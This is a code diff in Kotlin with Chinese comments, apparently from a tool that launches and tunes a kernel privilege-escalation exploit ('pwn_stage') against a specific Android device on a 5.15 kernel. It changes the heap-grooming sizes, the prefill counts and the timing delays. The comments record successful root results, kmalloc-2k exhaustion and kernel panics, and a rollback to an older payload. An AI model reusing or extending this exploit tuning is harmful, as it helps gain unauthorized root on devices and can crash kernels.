@@ -1746,24 +1746,18 @@ done
             return "env REBIRTH_SCAN=1 REBIRTH_TIMING=1 REBIRTH_DELAYS=${delays[phase % delays.size]} "
         }
         val is515Default = deviceInfo().kernel.startsWith("5.15.")
-        // X60 GT (g240cf8782771)：两次 PWN_SUCCESS 实证配方
-        // ① 12-26 13:27:48：纯默认 env（REBIRTH_SCAN=1 REBIRTH_TIMING=1，无 behind/prefill/groom 旋钮），
-        //    Stage A/B 均 0147 + delay=60 lead=0 qlag=500；
-        // ② 12-27 12:45:06：相位 1024/2304/25，Stage A/B 均 0147 + delay=104 lead=0 qlag=500。
-        // 而 [pwn-prev] 反复证实 1024/2304/25 下 Stage A post-root 会把 kmalloc-2k 顶到 free=0
-        // 并概率性 panic（STEP_ROOT stage=1 后 STEPPREFILL/STEPGROOM/STEPPIPE 阶段重启），
-        // 故首轮改为复现 12-26 的默认 env + 0147 前置 payload；重试再轮换其它旋钮。
+        // X60 GT (g240cf8782771)：【2026-12-29 完全回退 12-26 21:56 旧包】
+        // 旧包 payload A53843419_244004 带 CRASHMEM/STAGEA_OPTS，首轮 512/2560/40 +
+        // 完整原生 40 档 delay（40~208），CPU 扫描表 2364 在前、0147 在后；
+        // 后续改 0147 前置/默认 env/≤128us 上限后 [pwn-prev] 仍在 Stage A post-root
+        // （STEPPREFILL free=0 → STEP GROOM/PIPE）概率 panic。故整组参数与 payload 一起回退，
+        // 不做半套组合（旧 payload 不认新增的 REBIRTH_DELAYS/KP_BEHIND_SIZE 旋钮）。
         fun agi240ScanEnv(phase: Int): String {
-            val delays = "40,48,52,56,60,64,68,72,76,80,84,88,96,112,104,48,52,56," +
-                "60,64,68,72,76,80,84,48,56,64,72,80,120,128"
-            if (phase == 0) return "env REBIRTH_SCAN=1 REBIRTH_TIMING=1 "
-            val idx = phase - 1
-            val bsz = intArrayOf(1024, 512, 1024, 512, 256, 1536, 64, 2048)[idx % 8]
-            val p = intArrayOf(2304, 2560, 2560, 2304)[idx % 4]
-            val g = intArrayOf(25, 40, 40, 25)[idx % 4]
+            val bsz = intArrayOf(512, 1024, 256, 1536, 64, 2048)[phase % 6]
+            val p = intArrayOf(2560, 2304, 2816, 2176, 2944)[phase % 5]
+            val g = intArrayOf(40, 25, 60, 30, 45)[phase % 5]
             return "env REBIRTH_SCAN=1 REBIRTH_TIMING=1 " +
-                "KP_BEHIND_SIZE=$bsz REBIRTH_PREFILL_PLAIN=$p REBIRTH_GROOM_WAIT_MS=$g " +
-                "REBIRTH_DELAYS=$delays "
+                "KP_BEHIND_SIZE=$bsz REBIRTH_PREFILL_PLAIN=$p REBIRTH_GROOM_WAIT_MS=$g "
         }
         fun startStage(env: String) {
             // 【坑】环境变量必须经 env 传给 setsid 启动的程序。直接写 `setsid REBIRTH_SCAN=1 ./pwn_stage`
